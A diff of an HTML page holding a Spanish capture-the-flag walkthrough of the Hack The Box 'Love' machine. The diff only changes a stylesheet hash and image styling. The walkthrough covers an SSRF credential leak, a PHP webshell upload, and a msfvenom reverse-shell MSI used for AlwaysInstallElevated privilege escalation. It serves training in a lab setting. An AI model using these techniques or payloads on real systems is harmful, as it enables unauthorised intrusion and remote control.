@@ -65,7 +65,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.b542c2069173a6437c963df33773ba9d7c9ad7e72d8efb53c86d0b8b4e219b56.css" integrity="sha256-tULCBpFzpkN8lj3zN3O6nXya1&#43;ctjvtTyG0Li04hm1Y=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -207,11 +207,11 @@
 <p>Partimos realizando un escaneo de los puertos abiertos de la máquina víctima de la siguiente forma.
 <strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p- --open -sS -vvv --min-rate <span style="color:#a5d6ff">5000</span> -n -Pn 10.10.10.239 -oG allPorts
-</span></span></code></pre></div><img alt="Captura de Love Machine: Enumeración" width="471" height="366" decoding="async" src="/images/Pasted image 20251108011547.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Love Machine: Enumeración" width="471" height="366" decoding="async" src="/images/Pasted image 20251108011547.png">
 <p>Vemos que en el puerto 443 que corresponde al servicio HTTPS, nos muestra información sobre un subdominio llamado <code>staging.love.htb</code></p>
-<img alt="Captura de Love Machine: Enumeración" width="1164" height="191" loading="lazy" decoding="async" src="/images/Pasted image 20251108011952.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Enumeración" width="1164" height="191" loading="lazy" decoding="async" src="/images/Pasted image 20251108011952.png">
 <p>Por tanto procederemos a agregar el dominio y subdominio a nuestro <code>/etc/hosts</code></p>
-<img alt="Captura de Love Machine: Enumeración" width="701" height="218" loading="lazy" decoding="async" src="/images/Pasted image 20251108181655.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Enumeración" width="701" height="218" loading="lazy" decoding="async" src="/images/Pasted image 20251108181655.png">
 <h1 id="enumeración-http">
   Enumeración HTTP
   <a class="heading-link" href="#enumeraci%c3%b3n-http">
@@ -222,24 +222,24 @@
 <p>Primeramente corremos el script de nmap <code>http-enum</code> para realizar un fuzzeo rápido</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p80 --script http-enum 10.10.10.239
 </span></span></code></pre></div><p>Encontrando los siguientes directorios:</p>
-<img alt="Captura de Love Machine: Enumeración HTTP" width="1491" height="246" loading="lazy" decoding="async" src="/images/Pasted image 20251108181835.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Enumeración HTTP" width="1491" height="246" loading="lazy" decoding="async" src="/images/Pasted image 20251108181835.png">
 <p>Además vemos el puerto 5000 que corre el servicio <code>http</code> y el puerto 80.
 Enumerando el puerto 5000 vemos que solo tenemos una página que nos muestra el código 403, es decir que no estamos autorizados a ver el contenido</p>
-<img alt="Captura de Love Machine: Enumeración HTTP" width="1004" height="335" loading="lazy" decoding="async" src="/images/Pasted image 20251108012305.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Enumeración HTTP" width="1004" height="335" loading="lazy" decoding="async" src="/images/Pasted image 20251108012305.png">
 <p>En el puerto 80 probaremos el dominio <code>love.htb</code>, el cual contiene un login que nos pide ID</p>
-<img alt="Captura de Love Machine: Enumeración HTTP" width="693" height="431" loading="lazy" decoding="async" src="/images/Pasted image 20251108181949.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Enumeración HTTP" width="693" height="431" loading="lazy" decoding="async" src="/images/Pasted image 20251108181949.png">
 <p>y en la ruta  <code>love.htb/admin/index.php</code> encontramos otro login de administrador, que nos pide usuarios</p>
-<img alt="Captura de Love Machine: Enumeración HTTP" width="626" height="458" loading="lazy" decoding="async" src="/images/Pasted image 20251108182020.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Enumeración HTTP" width="626" height="458" loading="lazy" decoding="async" src="/images/Pasted image 20251108182020.png">
 <p>Ahora analizando el subdominio <code>staging.love.htb</code> tenemos una herramienta que nos permite escanear archivos</p>
-<img alt="Captura de Love Machine: Enumeración HTTP" width="1250" height="854" loading="lazy" decoding="async" src="/images/Pasted image 20251108182148.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Enumeración HTTP" width="1250" height="854" loading="lazy" decoding="async" src="/images/Pasted image 20251108182148.png">
 <p>En la ruta <code>http://staging.love.htb/beta.php</code> nos da la opción de poner algún url</p>
-<img alt="Captura de Love Machine: Enumeración HTTP" width="1036" height="396" loading="lazy" decoding="async" src="/images/Pasted image 20251108182216.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Enumeración HTTP" width="1036" height="396" loading="lazy" decoding="async" src="/images/Pasted image 20251108182216.png">
 <p>Como nos permite usar url probaremos realizar un SSRF, poniendo <code>http://localhost</code> vemos que carga la página del puerto 80 <code>love.htb</code></p>
-<img alt="Captura de Love Machine: Enumeración HTTP" width="1067" height="407" loading="lazy" decoding="async" src="/images/Pasted image 20251108182320.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Enumeración HTTP" width="1067" height="407" loading="lazy" decoding="async" src="/images/Pasted image 20251108182320.png">
 <p>Como vimos en el escaneo inicial que el puerto 5000 está corriendo el servicio <code>HTTP</code> probamos ver si hay alguna información relevante, y obtenemos las credenciales de administrador <code>admin:@LoveIsInTheAir!!!!</code></p>
-<img alt="Captura de Love Machine: Enumeración HTTP" width="991" height="645" loading="lazy" decoding="async" src="/images/Pasted image 20251108182545.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Enumeración HTTP" width="991" height="645" loading="lazy" decoding="async" src="/images/Pasted image 20251108182545.png">
 <p>Utilizamos las credenciales en <code>http://love.htb/admin/index.php</code> y entramos al dashboard de admin</p>
-<img alt="Captura de Love Machine: Enumeración HTTP" width="1903" height="873" loading="lazy" decoding="async" src="/images/Pasted image 20251108182700.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Enumeración HTTP" width="1903" height="873" loading="lazy" decoding="async" src="/images/Pasted image 20251108182700.png">
 <h1 id="explotación-de-votingsystem">
   Explotación de VotingSystem
   <a class="heading-link" href="#explotaci%c3%b3n-de-votingsystem">
@@ -248,38 +248,38 @@ Enumerando el puerto 5000 vemos que solo tenemos una página que nos muestra el 
   </a>
 </h1>
 <p>Buscando por vulnerabilidades de <code>VotingSystem</code> en la web, nos encontramos con lo siguiente</p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="1076" height="294" loading="lazy" decoding="async" src="/images/Pasted image 20251108182814.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="1076" height="294" loading="lazy" decoding="async" src="/images/Pasted image 20251108182814.png">
 <p>Viendo el payload tenemos lo siguiente</p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="1055" height="450" loading="lazy" decoding="async" src="/images/Pasted image 20251108182836.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="1055" height="450" loading="lazy" decoding="async" src="/images/Pasted image 20251108182836.png">
 <p>Se ve una petición POST hacia <code>/admin/candidates_add.php</code>, y que el código malicioso se inserta en un archivo subido llamado &ldquo;photo&rdquo;</p>
 <p>En el dashboard existe el botón de <code>candidates</code></p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="275" height="521" loading="lazy" decoding="async" src="/images/Pasted image 20251108183019.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="275" height="521" loading="lazy" decoding="async" src="/images/Pasted image 20251108183019.png">
 <p>Al agregar un candidato nos pide crear una <code>Position</code></p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="782" height="667" loading="lazy" decoding="async" src="/images/Pasted image 20251108183041.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="782" height="667" loading="lazy" decoding="async" src="/images/Pasted image 20251108183041.png">
 <p>Y el campo de position también está en el dashboard, lo creamos</p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="790" height="320" loading="lazy" decoding="async" src="/images/Pasted image 20251108183107.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="790" height="320" loading="lazy" decoding="async" src="/images/Pasted image 20251108183107.png">
 <p>Y ahora llenamos los campos, subiendo una imagen cualquiera</p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="797" height="667" loading="lazy" decoding="async" src="/images/Pasted image 20251108183151.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="797" height="667" loading="lazy" decoding="async" src="/images/Pasted image 20251108183151.png">
 <p>Interceptamos la petición con <code>burpsuite</code> y agregamos la siguiente webshell</p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="808" height="137" loading="lazy" decoding="async" src="/images/Pasted image 20251108183347.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="808" height="137" loading="lazy" decoding="async" src="/images/Pasted image 20251108183347.png">
 <p>Quedando la petición de la siguiente forma, cambiando la extensión del <code>filename=</code> a <code>.php</code></p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="610" height="624" loading="lazy" decoding="async" src="/images/Pasted image 20251108183419.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="610" height="624" loading="lazy" decoding="async" src="/images/Pasted image 20251108183419.png">
 <p>Vemos que en la web se ve la foto con un error</p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="1563" height="339" loading="lazy" decoding="async" src="/images/Pasted image 20251108183505.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="1563" height="339" loading="lazy" decoding="async" src="/images/Pasted image 20251108183505.png">
 <p>Inspeccionando la foto encontramos la ruta <code>images/gato.php</code></p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="745" height="360" loading="lazy" decoding="async" src="/images/Pasted image 20251108183549.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="745" height="360" loading="lazy" decoding="async" src="/images/Pasted image 20251108183549.png">
 <p>Ahora usamos el parametro cmd para usar algun comando de la siguiente forma <code>http://love.htb/images/gato.php?cmd=whoami</code></p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="667" height="117" loading="lazy" decoding="async" src="/images/Pasted image 20251108183628.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="667" height="117" loading="lazy" decoding="async" src="/images/Pasted image 20251108183628.png">
 <p>En <code>https://www.revshells.com/</code> buscamos una reverse shell en powershell encoded en base64</p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="1160" height="881" loading="lazy" decoding="async" src="/images/Pasted image 20251108183733.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="1160" height="881" loading="lazy" decoding="async" src="/images/Pasted image 20251108183733.png">
 <p>Nos ponemos en escucha</p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="569" height="132" loading="lazy" decoding="async" src="/images/Pasted image 20251108183811.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="569" height="132" loading="lazy" decoding="async" src="/images/Pasted image 20251108183811.png">
 <p>y mandamos el codigo de powershell</p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="1658" height="181" loading="lazy" decoding="async" src="/images/Pasted image 20251108183833.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="1658" height="181" loading="lazy" decoding="async" src="/images/Pasted image 20251108183833.png">
 <p>Obteniendo la shell</p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="829" height="277" loading="lazy" decoding="async" src="/images/Pasted image 20251108183853.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="829" height="277" loading="lazy" decoding="async" src="/images/Pasted image 20251108183853.png">
 <p>Obtenemos la flag de usuario</p>
-<img alt="Captura de Love Machine: Explotación de VotingSystem" width="789" height="388" loading="lazy" decoding="async" src="/images/Pasted image 20251108190313.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Explotación de VotingSystem" width="789" height="388" loading="lazy" decoding="async" src="/images/Pasted image 20251108190313.png">
 <h1 id="escalada-de-privilegios">
   Escalada de privilegios
   <a class="heading-link" href="#escalada-de-privilegios">
@@ -289,34 +289,34 @@ Enumerando el puerto 5000 vemos que solo tenemos una página que nos muestra el 
 </h1>
 <p>Utilizaremos la herramienta <code>Winpeas</code> para buscar formas de escalar privilegios en windows, del siguiente link de github <code>https://github.com/peass-ng/PEASS-ng/releases/tag/20251101-a416400b</code></p>
 <p>Descargamos la versión <code>WinPEASx64.exe</code></p>
-<img alt="Captura de Love Machine: Escalada de privilegios" width="1431" height="616" loading="lazy" decoding="async" src="/images/Pasted image 20251108190614.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Escalada de privilegios" width="1431" height="616" loading="lazy" decoding="async" src="/images/Pasted image 20251108190614.png">
 <p>Para descargarlo usaremos wget</p>
-<img alt="Captura de Love Machine: Escalada de privilegios" width="1063" height="675" loading="lazy" decoding="async" src="/images/Pasted image 20251108190703.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Escalada de privilegios" width="1063" height="675" loading="lazy" decoding="async" src="/images/Pasted image 20251108190703.png">
 <p>Corremos el script con el siguiente comando, el script si no muestra nada mientras carga debemos esperar</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>./winPEASx64.<span style="color:#79c0ff">exe</span>
 </span></span></code></pre></div><p>Encontramos una forma de escalar privilegios</p>
-<img alt="Captura de Love Machine: Escalada de privilegios" width="1617" height="140" loading="lazy" decoding="async" src="/images/Pasted image 20251108192234.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Escalada de privilegios" width="1617" height="140" loading="lazy" decoding="async" src="/images/Pasted image 20251108192234.png">
 <p>Tenemos los parámetros</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>AlwaysInstallElevated set to <span style="color:#a5d6ff">1</span> <span style="color:#ff7b72">in</span> HKLM!
 </span></span><span style="display:flex;"><span>AlwaysInstallElevated set to <span style="color:#a5d6ff">1</span> <span style="color:#ff7b72">in</span> HKCU!
 </span></span></code></pre></div><p>Si vemos el link que nos recomiendan en hacktricks <code>https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html#alwaysinstallelevated</code>
 Nos dice que podemos ejecutar archivos <code>.msi</code> como administrator</p>
-<img alt="Captura de Love Machine: Escalada de privilegios" width="789" height="205" loading="lazy" decoding="async" src="/images/Pasted image 20251108192356.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Escalada de privilegios" width="789" height="205" loading="lazy" decoding="async" src="/images/Pasted image 20251108192356.png">
 <p>y nos dan un script que permite agregar un usuario</p>
-<img alt="Captura de Love Machine: Escalada de privilegios" width="814" height="160" loading="lazy" decoding="async" src="/images/Pasted image 20251108192442.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Escalada de privilegios" width="814" height="160" loading="lazy" decoding="async" src="/images/Pasted image 20251108192442.png">
 <p>Pero nosotros crearemos una reverse shell con <code>msfvenom</code> y se ejecutará como <code>administrator</code>, dandonos la shell con ese privilegio. Utilizaremos el siguiente comando</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>msfvenom -p windows/x64/shell_reverse_tcp <span style="color:#79c0ff">LHOST</span><span style="color:#ff7b72;font-weight:bold">=</span>10.10.14.10 <span style="color:#79c0ff">LPORT</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">4444</span> -f msi -o reverse.msi
-</span></span></code></pre></div><img alt="Captura de Love Machine: Escalada de privilegios" width="1266" height="218" loading="lazy" decoding="async" src="/images/Pasted image 20251108192826.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Love Machine: Escalada de privilegios" width="1266" height="218" loading="lazy" decoding="async" src="/images/Pasted image 20251108192826.png">
 <p>Compartimos el archivo con un servidor web, y nos ponemos en escucha en el puerto 4444</p>
-<img alt="Captura de Love Machine: Escalada de privilegios" width="778" height="231" loading="lazy" decoding="async" src="/images/Pasted image 20251108192907.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Escalada de privilegios" width="778" height="231" loading="lazy" decoding="async" src="/images/Pasted image 20251108192907.png">
 <p>y en la máquina víctima descargamos el archivo con wget</p>
-<img alt="Captura de Love Machine: Escalada de privilegios" width="1069" height="277" loading="lazy" decoding="async" src="/images/Pasted image 20251108193002.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Escalada de privilegios" width="1069" height="277" loading="lazy" decoding="async" src="/images/Pasted image 20251108193002.png">
 <p>Para correr nuestro <code>reverse.msi</code> utilizaremos el siguiente comando</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>msiexec /quiet /i reverse.<span style="color:#79c0ff">msi</span>
 </span></span></code></pre></div><p>Y obtenemos la consola como administrator</p>
-<img alt="Captura de Love Machine: Escalada de privilegios" width="895" height="425" loading="lazy" decoding="async" src="/images/Pasted image 20251108193111.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Escalada de privilegios" width="895" height="425" loading="lazy" decoding="async" src="/images/Pasted image 20251108193111.png">
 <p>Y obtenemos la flag de root.txt</p>
-<img alt="Captura de Love Machine: Escalada de privilegios" width="633" height="326" loading="lazy" decoding="async" src="/images/Pasted image 20251108193141.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Love Machine: Escalada de privilegios" width="633" height="326" loading="lazy" decoding="async" src="/images/Pasted image 20251108193141.png">
 
       </div>
 
